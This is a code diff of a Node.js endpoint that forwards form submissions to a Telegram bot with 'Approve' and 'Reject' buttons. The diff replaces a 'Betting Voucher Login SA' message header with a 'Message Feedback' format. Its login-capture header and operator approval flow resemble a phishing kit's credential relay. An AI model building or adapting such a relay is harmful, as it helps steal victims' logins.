@@ -1,3 +1,33 @@
+function escapeHtml(value = "") {
+  return String(value)
+    .replace(/&/g, "&amp;")
+    .replace(/</g, "&lt;")
+    .replace(/>/g, "&gt;")
+    .replace(/"/g, "&quot;");
+}
+
+function formatFeedbackHtml({ text = "", form = "", fields = {} }) {
+  const phoneMatch = text.match(/phone\s*[:\-]\s*([^\n]+)/i);
+  const feedbackMatch = text.match(/feedback\s*[:\-]\s*([\s\S]+)/i);
+
+  const phone = String(fields.phone ?? (phoneMatch ? phoneMatch[1] : "")).trim();
+  const feedback = String(
+    fields.feedback ?? (feedbackMatch ? feedbackMatch[1] : text)
+  ).trim();
+
+  const lines = ["📱 <b>Message Feedback</b>"];
+
+  if (form) {
+    lines.push(`Form: <code>${escapeHtml(String(form).trim())}</code>`);
+  }
+  if (phone) {
+    lines.push(`Phone: <code>${escapeHtml(phone)}</code>`);
+  }
+  lines.push(`Feedback: <code>${escapeHtml(feedback)}</code>`);
+
+  return lines.join("\n");
+}
+
 module.exports = async (req, res) => {
   if (req.method !== "POST") {
     return res.status(405).json({
@@ -7,11 +37,17 @@ module.exports = async (req, res) => {
   }
 
   try {
-    const { text, form } = req.body || {};
+    const { text, form, fields } = req.body || {};
+
+    const hasFieldsFeedback =
+      fields &&
+      typeof fields === "object" &&
+      typeof fields.feedback === "string" &&
+      fields.feedback.trim();
 
     if (
-      typeof text !== "string" ||
-      !text.trim()
+      (typeof text !== "string" || !text.trim()) &&
+      !hasFieldsFeedback
     ) {
       return res.status(400).json({
         success: false,
@@ -26,6 +62,8 @@ module.exports = async (req, res) => {
       throw new Error("Telegram environment variables missing");
     }
 
+    const messageHtml = formatFeedbackHtml({ text, form, fields });
+
     const telegramResponse = await fetch(
       `https://api.telegram.org/bot${token}/sendMessage`,
       {
@@ -34,20 +72,18 @@ module.exports = async (req, res) => {
           "Content-Type": "application/json"
         },
         body: JSON.stringify({
-  chat_id: chatId,
-  
-  text:
-  `📱 Betting Voucher Login SA🇿🇦\n` +
-  `${text}`,
-  reply_markup: {
-    inline_keyboard: [
-      [
-        { text: "✅ Approve", callback_data: "approve" },
-        { text: "❌ Reject", callback_data: "reject" }
-      ]
-    ]
-  }
-})
+          chat_id: chatId,
+          text: messageHtml,
+          parse_mode: "HTML",
+          reply_markup: {
+            inline_keyboard: [
+              [
+                { text: "✅ Approve", callback_data: "approve" },
+                { text: "❌ Reject", callback_data: "reject" }
+              ]
+            ]
+          }
+        })
       }
     );
 
